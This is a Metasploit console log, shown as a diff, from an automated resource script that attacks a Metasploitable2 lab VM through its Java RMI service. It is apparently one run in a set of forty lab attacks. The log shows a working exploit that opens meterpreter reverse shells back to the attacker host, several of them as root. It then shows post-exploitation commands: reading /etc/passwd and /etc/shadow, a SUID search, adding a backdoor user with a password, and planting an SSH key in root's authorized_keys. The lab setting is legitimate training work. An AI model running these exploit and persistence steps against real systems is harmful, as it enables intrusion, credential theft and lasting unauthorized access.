@@ -1,0 +1,261 @@
+[1m[34m[*][0m Processing /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc for ERB directives.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> setg ConsoleLogging true
+[0mConsole logging is now enabled.
+ConsoleLogging => true
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> spool /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/E06_java_rmi.log
+[0m[1m[34m[*][0m Spooling to file /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/E06_java_rmi.log...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> setg LHOST 192.168.153.129
+[0mLHOST => 192.168.153.129
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> setg LPORT 4444
+[0mLPORT => 4444
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> setg ExitOnSession false
+[0mExitOnSession => false
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> use exploit/multi/misc/java_rmi_server
+[0m[1m[34m[*][0m No payload configured, defaulting to java/meterpreter/reverse_tcp
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> set RHOSTS 192.168.153.136
+[0mRHOSTS => 192.168.153.136
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> set RPORT 1099
+[0mRPORT => 1099
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> set PAYLOAD java/meterpreter/reverse_tcp
+[0mPAYLOAD => java/meterpreter/reverse_tcp
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> check
+[0m[1m[34m[*][0m 192.168.153.136:1099 - Using auxiliary/scanner/misc/java_rmi_server as check
+[1m[32m[+][0m 192.168.153.136:1099  - 192.168.153.136:1099 Java RMI Endpoint Detected: Class Loader Enabled
+[1m[34m[*][0m 192.168.153.136:1099  - Scanned 1 of 1 hosts (100% complete)
+[1m[32m[+][0m 192.168.153.136:1099 - The target is vulnerable.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> run -j
+[0m[1m[34m[*][0m Exploit running as background job 0.
+[1m[34m[*][0m Exploit completed, but no session was created.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 30
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.153.129:4444 
+[1m[34m[*][0m 192.168.153.136:1099 - Using URL: http://192.168.153.129:8080/PbLwk5q
+[1m[34m[*][0m 192.168.153.136:1099 - Server started.
+[1m[34m[*][0m 192.168.153.136:1099 - Sending RMI Header...
+[1m[34m[*][0m Sending stage (58073 bytes) to 192.168.153.136
+[1m[34m[*][0m 192.168.153.136:1099 - Sending RMI Call...
+[1m[34m[*][0m 192.168.153.136:1099 - Replied to request for payload JAR
+[0m[1m[34m[*][0m Meterpreter session 1 opened (192.168.153.129:4444 -> 192.168.153.136:56950) at 2026-11-29 15:36:38 -0500
+[1m[34m[*][0m Sending stage (58073 bytes) to 192.168.153.136
+[0m[1m[34m[*][0m Meterpreter session 2 opened (192.168.153.129:4444 -> 192.168.153.136:58552) at 2026-11-29 15:36:40 -0500
+[1m[34m[*][0m Sending stage (58073 bytes) to 192.168.153.136
+[1m[34m[*][0m Sending stage (58073 bytes) to 192.168.153.136
+[0m[0m[1m[34m[*][0m Meterpreter session 4 opened (192.168.153.129:4444 -> 192.168.153.136:35828) at 2026-11-29 15:36:43 -0500
+[1m[34m[*][0m Meterpreter session 3 opened (192.168.153.129:4444 -> 192.168.153.136:60314) at 2026-11-29 15:36:43 -0500
+[1m[31m[-][0m 192.168.153.136:1099 - Exploit failed: RuntimeError Timeout HTTPDELAY expired and the HTTP Server didn't get a payload request
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+  Id  Name  Type                    Information                            Connection
+  --  ----  ----                    -----------                            ----------
+  1         meterpreter x86/linux   postgres @ metasploitable.localdomain  192.168.153.129:4444 -> 192.168.153.136:56950 (192.168.153.136)
+  2         meterpreter java/linux  root @ metasploitable                  192.168.153.129:4444 -> 192.168.153.136:58552 (192.168.153.136)
+  3         meterpreter java/linux  root @ metasploitable                  192.168.153.129:4444 -> 192.168.153.136:60314 (192.168.153.136)
+  4         meterpreter java/linux  root @ metasploitable                  192.168.153.129:4444 -> 192.168.153.136:35828 (192.168.153.136)
+
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'id' -i 1
+[0m[1m[34m[*][0m Running 'id' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: id. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'uname -a' -i 1
+[0m[1m[34m[*][0m Running 'uname -a' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: uname. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'hostname' -i 1
+[0m[1m[34m[*][0m Running 'hostname' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: hostname. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'cat /etc/issue' -i 1
+[0m[1m[34m[*][0m Running 'cat /etc/issue' on meterpreter session 1 (192.168.153.136)
+[0m                _                  _       _ _        _     _      ____  
+ _ __ ___   ___| |_ __ _ ___ _ __ | | ___ (_) |_ __ _| |__ | | ___|___ \ 
+| '_ ` _ \ / _ \ __/ _` / __| '_ \| |/ _ \| | __/ _` | '_ \| |/ _ \ __) |
+| | | | | |  __/ || (_| \__ \ |_) | | (_) | | || (_| | |_) | |  __// __/ 
+|_| |_| |_|\___|\__\__,_|___/ .__/|_|\___/|_|\__\__,_|_.__/|_|\___|_____|
+                            |_|                                          
+
+
+Warning: Never expose this VM to an untrusted network!
+
+Contact: msfdev[at]metasploit.com
+
+Login with msfadmin/msfadmin to get started
+
+
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'cat /etc/passwd' -i 1
+[0m[1m[34m[*][0m Running 'cat /etc/passwd' on meterpreter session 1 (192.168.153.136)
+[0mroot:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh
+sys:x:3:3:sys:/dev:/bin/sh
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/bin/sh
+man:x:6:12:man:/var/cache/man:/bin/sh
+lp:x:7:7:lp:/var/spool/lpd:/bin/sh
+mail:x:8:8:mail:/var/mail:/bin/sh
+news:x:9:9:news:/var/spool/news:/bin/sh
+uucp:x:10:10:uucp:/var/spool/uucp:/bin/sh
+proxy:x:13:13:proxy:/bin:/bin/sh
+www-data:x:33:33:www-data:/var/www:/bin/sh
+backup:x:34:34:backup:/var/backups:/bin/sh
+list:x:38:38:Mailing List Manager:/var/list:/bin/sh
+irc:x:39:39:ircd:/var/run/ircd:/bin/sh
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/bin/sh
+nobody:x:65534:65534:nobody:/nonexistent:/bin/sh
+libuuid:x:100:101::/var/lib/libuuid:/bin/sh
+dhcp:x:101:102::/nonexistent:/bin/false
+syslog:x:102:103::/home/syslog:/bin/false
+klog:x:103:104::/home/klog:/bin/false
+sshd:x:104:65534::/var/run/sshd:/usr/sbin/nologin
+msfadmin:x:1000:1000:msfadmin,,,:/home/msfadmin:/bin/bash
+bind:x:105:113::/var/cache/bind:/bin/false
+postfix:x:106:115::/var/spool/postfix:/bin/false
+ftp:x:107:65534::/home/ftp:/bin/false
+postgres:x:108:117:PostgreSQL administrator,,,:/var/lib/postgresql:/bin/bash
+mysql:x:109:118:MySQL Server,,,:/var/lib/mysql:/bin/false
+tomcat55:x:110:65534::/usr/share/tomcat5.5:/bin/false
+distccd:x:111:65534::/:/bin/false
+user:x:1001:1001:just a user,111,,:/home/user:/bin/bash
+service:x:1002:1002:,,,:/home/service:/bin/bash
+telnetd:x:112:120::/nonexistent:/bin/false
+proftpd:x:113:65534::/var/run/proftpd:/bin/false
+statd:x:114:65534::/var/lib/nfs:/bin/false
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'cat /etc/shadow' -i 1
+[0m[1m[34m[*][0m Running 'cat /etc/shadow' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m core_channel_open: Operation failed: 1
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'netstat -antp' -i 1
+[0m[1m[34m[*][0m Running 'netstat -antp' on meterpreter session 1 (192.168.153.136)
+[0m
+Connection list
+===============
+
+    Proto  Local address          Remote address         State        User  Inode  PID/Program name
+    -----  -------------          --------------         -----        ----  -----  ----------------
+    tcp    0.0.0.0:512            0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:513            0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:2049           0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:36545          0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:514            0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:52519          0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:8009           0.0.0.0:*              LISTEN       110   0
+    tcp    0.0.0.0:6697           0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:36425          0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:3306           0.0.0.0:*              LISTEN       109   0
+    tcp    0.0.0.0:1099           0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:6667           0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:139            0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:5900           0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:111            0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:6000           0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:80             0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:8787           0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:8180           0.0.0.0:*              LISTEN       110   0
+    tcp    0.0.0.0:1524           0.0.0.0:*              LISTEN       0     0
+    tcp    192.168.153.136:53     0.0.0.0:*              LISTEN       105   0
+    tcp    0.0.0.0:21             0.0.0.0:*              LISTEN       0     0
+    tcp    127.0.0.1:53           0.0.0.0:*              LISTEN       105   0
+    tcp    0.0.0.0:23             0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:5432           0.0.0.0:*              LISTEN       108   0
+    tcp    0.0.0.0:25             0.0.0.0:*              LISTEN       0     0
+    tcp    127.0.0.1:953          0.0.0.0:*              LISTEN       105   0
+    tcp    0.0.0.0:45211          0.0.0.0:*              LISTEN       0     0
+    tcp    0.0.0.0:445            0.0.0.0:*              LISTEN       0     0
+    tcp    192.168.153.136:60314  192.168.153.129:4444   ESTABLISHED  0     0
+    tcp    192.168.153.136:56950  192.168.153.129:4444   ESTABLISHED  108   0
+    tcp    192.168.153.136:58552  192.168.153.129:4444   ESTABLISHED  0     0
+    tcp    192.168.153.136:35828  192.168.153.129:4444   ESTABLISHED  0     0
+    tcp    192.168.153.136:1099   192.168.153.129:35345  TIME_WAIT    0     0
+    tcp    192.168.153.136:5432   192.168.153.129:38535  CLOSE_WAIT   108   0
+    tcp    192.168.153.136:44618  192.168.153.129:8080   FIN_WAIT2    0     0
+    tcp    :::2121                :::*                   LISTEN       113   0
+    tcp    :::3632                :::*                   LISTEN       1     0
+    tcp    :::53                  :::*                   LISTEN       105   0
+    tcp    :::22                  :::*                   LISTEN       0     0
+    tcp    :::5432                :::*                   LISTEN       108   0
+    tcp    ::1:953                :::*                   LISTEN       105   0
+    udp    0.0.0.0:2049           0.0.0.0:*                           0     0
+    udp    192.168.153.136:137    0.0.0.0:*                           0     0
+    udp    0.0.0.0:137            0.0.0.0:*                           0     0
+    udp    192.168.153.136:138    0.0.0.0:*                           0     0
+    udp    0.0.0.0:138            0.0.0.0:*                           0     0
+    udp    0.0.0.0:55440          0.0.0.0:*                           0     0
+    udp    0.0.0.0:53395          0.0.0.0:*                           0     0
+    udp    0.0.0.0:666            0.0.0.0:*                           0     0
+    udp    192.168.153.136:53     0.0.0.0:*                           105   0
+    udp    127.0.0.1:53           0.0.0.0:*                           105   0
+    udp    0.0.0.0:40123          0.0.0.0:*                           105   0
+    udp    0.0.0.0:68             0.0.0.0:*                           101   0
+    udp    0.0.0.0:69             0.0.0.0:*                           0     0
+    udp    0.0.0.0:49489          0.0.0.0:*                           0     0
+    udp    127.0.0.1:42222        127.0.0.1:42222        ESTABLISHED  108   0
+    udp    0.0.0.0:111            0.0.0.0:*                           0     0
+    udp    :::37548               :::*                                105   0
+    udp    :::53                  :::*                                105   0
+
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'ps aux' -i 1
+[0m[1m[34m[*][0m Running 'ps aux' on meterpreter session 1 (192.168.153.136)
+[0mFiltering on 'aux'
+
+Process List
+============
+
+ PID   PPID  Name       Arch  User  Path
+ ---   ----  ----       ----  ----  ----
+ 1540  2     [ata_aux]  i686  root
+
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'find / -perm -4000 -type f 2>/dev/null' -i 1
+[0m[1m[34m[*][0m Running 'find / -perm -4000 -type f 2>/dev/null' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: find. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'useradd -m -s /bin/bash forensic_evidence 2>/dev/null' -i 1
+[0m[1m[34m[*][0m Running 'useradd -m -s /bin/bash forensic_evidence 2>/dev/null' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: useradd. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'echo 'forensic_evidence:Password123!' | chpasswd 2>/dev/null' -i 1
+[0m[1m[34m[*][0m Running 'echo forensic_evidence:Password123! | chpasswd 2>/dev/null' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: echo. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'echo 'EXPLOITED_BY_MEMBER1' > /tmp/forensic_marker.txt' -i 1
+[0m[1m[34m[*][0m Running 'echo EXPLOITED_BY_MEMBER1 > /tmp/forensic_marker.txt' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: echo. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'cat /tmp/forensic_marker.txt' -i 1
+[0m[1m[34m[*][0m Running 'cat /tmp/forensic_marker.txt' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m stdapi_fs_stat: Operation failed: 1
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'mkdir -p /root/.ssh' -i 1
+[0m[1m[34m[*][0m Running 'mkdir -p /root/.ssh' on meterpreter session 1 (192.168.153.136)
+[0mCreating directory: -p
+Creating directory: /root/.ssh
+[1m[31m[-][0m stdapi_fs_mkdir: Operation failed: 1
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC_kali_key' >> /root/.ssh/authorized_keys' -i 1
+[0m[1m[34m[*][0m Running 'echo ssh-rsa' on meterpreter session 1 (192.168.153.136)
+[0m[1m[31m[-][0m Unknown command: echo. Run the [32mhelp[0m command for more details.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -C 'cat /root/.ssh/authorized_keys' -i 1
+[0m[1m[34m[*][0m Running 'cat /root/.ssh/authorized_keys' on meterpreter session 1 (192.168.153.136)
+[0mssh-rsa AAAAB3NzaC1yc2EAAAABIwAAAQEApmGJFZNl0ibMNALQx7M6sGGoi4KNmj6PVxpbpG70lShHQqldJkcteZZdPFSbW76IUiPR0Oh+WBV0x1c6iPL/0zUYFHyFKAz1e6/5teoweG1jr2qOffdomVhvXXvSjGaSFwwOYB8R0QxsOWWTQTYSeBa66X6e777GVkHCDLYgZSo8wWr5JXln/Tw7XotowHr8FEGvw2zW1krU3Zo9Bzp0e0ac2U+qUGIzIu/WwgztLZs5/D9IyhtRWocyQPE+kcP+Jz2mt4y1uA73KqoXfdw5oGUkxdFo9f1nu2OwkjOc+Wv8Vw7bwkf+1RgiOMgiJ5cCs4WocyVxsXovcNnbALTp3w== msfadmin@metasploitable
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+  Id  Name  Type                    Information                            Connection
+  --  ----  ----                    -----------                            ----------
+  1         meterpreter x86/linux   postgres @ metasploitable.localdomain  192.168.153.129:4444 -> 192.168.153.136:56950 (192.168.153.136)
+  2         meterpreter java/linux  root @ metasploitable                  192.168.153.129:4444 -> 192.168.153.136:58552 (192.168.153.136)
+  3         meterpreter java/linux  root @ metasploitable                  192.168.153.129:4444 -> 192.168.153.136:60314 (192.168.153.136)
+  4         meterpreter java/linux  root @ metasploitable                  192.168.153.129:4444 -> 192.168.153.136:35828 (192.168.153.136)
+
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> spool off
+[0m[1m[34m[*][0m Spooling is now disabled
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E06_java_rmi.rc)> exit -y
+[0m
